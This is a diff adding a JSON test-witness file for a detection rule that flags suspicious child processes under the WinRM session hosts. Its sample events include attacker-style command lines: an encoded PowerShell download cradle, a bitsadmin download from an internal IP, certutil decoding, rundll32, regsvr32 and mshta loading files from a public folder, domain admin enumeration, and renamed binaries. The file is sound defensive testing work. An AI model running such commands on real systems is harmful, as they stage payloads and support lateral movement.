@@ -1,0 +1,377 @@
+{
+ "automaton": {
+  "atoms": 8,
+  "classes": 26,
+  "fields": 4,
+  "states": 204,
+  "tests": 19
+ },
+ "automaton_sha256": "d4582a0c208857b0e9bae2f85d794044deb43a05e05cd03968017dcaab9fbd3a",
+ "digest": "7e50123865d45c363b0e2dd5b6c7e4e58ba6b0d3b59e20810997c033e609e34a",
+ "format": 1,
+ "kind": "rule",
+ "rule": "T1021.006_wsmprovhost_suspicious_child",
+ "rule_file": "detect/detections/T1021.006_wsmprovhost_suspicious_child/rule.yml",
+ "rule_sha256": "7378089c22234e902e7af53240a50501a6196547dfde653463ffb8bbc1c43d9b",
+ "unicode": "15.1.0",
+ "witnesses": [
+  {
+   "event": {
+    "Image": "\\cmd.exe",
+    "ParentImage": "\\winrshost.exe"
+   },
+   "fires": true,
+   "name": "shortest event that fires"
+  },
+  {
+   "event": {
+    "Image": "\\cmd.exe",
+    "ParentImage": "\\winrshost.ex"
+   },
+   "fires": false,
+   "name": "nearest event that stays quiet"
+  },
+  {
+   "event": {
+    "CommandLine": "\"C:\\Windows\\system32\\cmd.exe\" /c \"echo LAB-SRV01 rasd_1a2b3c4d\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "OriginalFileName": "Cmd.Exe",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "red: winrm_access_validation emulation"
+   },
+   "fires": true,
+   "name": "true_positive #1"
+  },
+  {
+   "event": {
+    "CommandLine": "cmd.exe /c whoami /all",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "cmd.exe started over WinRM (Image only, no OriginalFileName in this telemetry)"
+   },
+   "fires": true,
+   "name": "true_positive #2"
+  },
+  {
+   "event": {
+    "CommandLine": "svc.exe /c net group \"Domain Admins\" /domain",
+    "EventID": 1,
+    "Image": "C:\\Users\\Public\\svc.exe",
+    "OriginalFileName": "Cmd.Exe",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "renamed cmd.exe (OriginalFileName only)"
+   },
+   "fires": true,
+   "name": "true_positive #3"
+  },
+  {
+   "event": {
+    "CommandLine": "cmd.exe /c ipconfig /all",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "OriginalFileName": "Cmd.Exe",
+    "ParentCommandLine": "winrshost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\winrshost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "winrs command: cmd.exe under winrshost.exe"
+   },
+   "fires": true,
+   "name": "true_positive #4"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -NoP -NonI -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "encoded powershell.exe under the session host (Image only)"
+   },
+   "fires": true,
+   "name": "true_positive #5"
+  },
+  {
+   "event": {
+    "CommandLine": "pwsh.exe -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+    "EventID": 1,
+    "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "encoded pwsh.exe under the session host (Image only)"
+   },
+   "fires": true,
+   "name": "true_positive #6"
+  },
+  {
+   "event": {
+    "CommandLine": "wuauhelper.exe -NoP -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+    "EventID": 1,
+    "Image": "C:\\Users\\Public\\wuauhelper.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "renamed powershell.exe with an encoded command (OriginalFileName only)"
+   },
+   "fires": true,
+   "name": "true_positive #7"
+  },
+  {
+   "event": {
+    "CommandLine": "wuauhelper.exe -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+    "EventID": 1,
+    "Image": "C:\\Users\\Public\\wuauhelper.exe",
+    "OriginalFileName": "pwsh.dll",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "renamed pwsh.exe with an encoded command (OriginalFileName only)"
+   },
+   "fires": true,
+   "name": "true_positive #8"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe C:\\Users\\Public\\upd.dll,Start",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "rundll32 under the session host (Image only)"
+   },
+   "fires": true,
+   "name": "true_positive #9"
+  },
+  {
+   "event": {
+    "CommandLine": "regsvr32.exe /s C:\\Users\\Public\\upd.dll",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\regsvr32.exe",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "regsvr32 under the session host (Image only)"
+   },
+   "fires": true,
+   "name": "true_positive #10"
+  },
+  {
+   "event": {
+    "CommandLine": "mshta.exe C:\\Users\\Public\\upd.hta",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\mshta.exe",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "mshta under the session host (Image only)"
+   },
+   "fires": true,
+   "name": "true_positive #11"
+  },
+  {
+   "event": {
+    "CommandLine": "certutil.exe -decode C:\\Users\\Public\\a.b64 C:\\Users\\Public\\a.exe",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\certutil.exe",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "certutil under the session host (Image only)"
+   },
+   "fires": true,
+   "name": "true_positive #12"
+  },
+  {
+   "event": {
+    "CommandLine": "bitsadmin.exe /transfer job1 http://10.0.0.5/a C:\\Users\\Public\\a",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "bitsadmin under the session host (Image only)"
+   },
+   "fires": true,
+   "name": "true_positive #13"
+  },
+  {
+   "event": {
+    "CommandLine": "r.exe C:\\Users\\Public\\upd.dll,Start",
+    "EventID": 1,
+    "Image": "C:\\Users\\Public\\r.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "renamed rundll32 (OriginalFileName only)"
+   },
+   "fires": true,
+   "name": "true_positive #14"
+  },
+  {
+   "event": {
+    "CommandLine": "g.exe /s C:\\Users\\Public\\upd.dll",
+    "EventID": 1,
+    "Image": "C:\\Users\\Public\\g.exe",
+    "OriginalFileName": "REGSVR32.EXE",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "renamed regsvr32 (OriginalFileName only)"
+   },
+   "fires": true,
+   "name": "true_positive #15"
+  },
+  {
+   "event": {
+    "CommandLine": "m.exe C:\\Users\\Public\\upd.hta",
+    "EventID": 1,
+    "Image": "C:\\Users\\Public\\m.exe",
+    "OriginalFileName": "MSHTA.EXE",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "renamed mshta (OriginalFileName only)"
+   },
+   "fires": true,
+   "name": "true_positive #16"
+  },
+  {
+   "event": {
+    "CommandLine": "c.exe -decode C:\\Users\\Public\\a.b64 C:\\Users\\Public\\a.exe",
+    "EventID": 1,
+    "Image": "C:\\Users\\Public\\c.exe",
+    "OriginalFileName": "CertUtil.exe",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "renamed certutil (OriginalFileName only)"
+   },
+   "fires": true,
+   "name": "true_positive #17"
+  },
+  {
+   "event": {
+    "CommandLine": "b.exe /transfer job1 http://10.0.0.5/a C:\\Users\\Public\\a",
+    "EventID": 1,
+    "Image": "C:\\Users\\Public\\b.exe",
+    "OriginalFileName": "bitsadmin.exe",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "renamed bitsadmin (OriginalFileName only)"
+   },
+   "fires": true,
+   "name": "true_positive #18"
+  },
+  {
+   "event": {
+    "CommandLine": "C:\\Windows\\system32\\wsmprovhost.exe -Embedding",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "OriginalFileName": "wsmprovhost.exe",
+    "ParentCommandLine": "C:\\Windows\\System32\\svchost.exe",
+    "ParentImage": "C:\\Windows\\System32\\svchost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "the session host itself, started by svchost (every WinRM connection)"
+   },
+   "fires": false,
+   "name": "true_negative #1"
+  },
+  {
+   "event": {
+    "CommandLine": "ipconfig.exe /all",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\ipconfig.exe",
+    "OriginalFileName": "ipconfig.exe",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "native command over remoting: ipconfig.exe"
+   },
+   "fires": false,
+   "name": "true_negative #2"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -NoProfile -File C:\\Scripts\\inventory.ps1",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "PowerShell script over remoting, not encoded"
+   },
+   "fires": false,
+   "name": "true_negative #3"
+  },
+  {
+   "event": {
+    "CommandLine": "agent.exe -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+    "EventID": 1,
+    "Image": "C:\\Program Files\\Backup\\agent.exe",
+    "OriginalFileName": "agent.exe",
+    "ParentCommandLine": "wsmprovhost.exe -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+    "User": "LAB\\labadmin",
+    "_case": "encoded-looking argument to a non-PowerShell binary over remoting"
+   },
+   "fires": false,
+   "name": "true_negative #4"
+  },
+  {
+   "event": {
+    "CommandLine": "cmd.exe /c dir",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "OriginalFileName": "Cmd.Exe",
+    "ParentCommandLine": "C:\\Windows\\explorer.exe",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "User": "LAB\\labadmin",
+    "_case": "cmd.exe started from Explorer (not WinRM)"
+   },
+   "fires": false,
+   "name": "true_negative #5"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentCommandLine": "C:\\Windows\\explorer.exe",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "User": "LAB\\labadmin",
+    "_case": "encoded PowerShell from Explorer (not WinRM: the T1059.001 rule covers it)"
+   },
+   "fires": false,
+   "name": "true_negative #6"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe shell32.dll,Control_RunDLL desk.cpl",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentCommandLine": "C:\\Windows\\explorer.exe",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "User": "LAB\\labadmin",
+    "_case": "rundll32 control panel applet from Explorer (not WinRM)"
+   },
+   "fires": false,
+   "name": "true_negative #7"
+  }
+ ]
+}
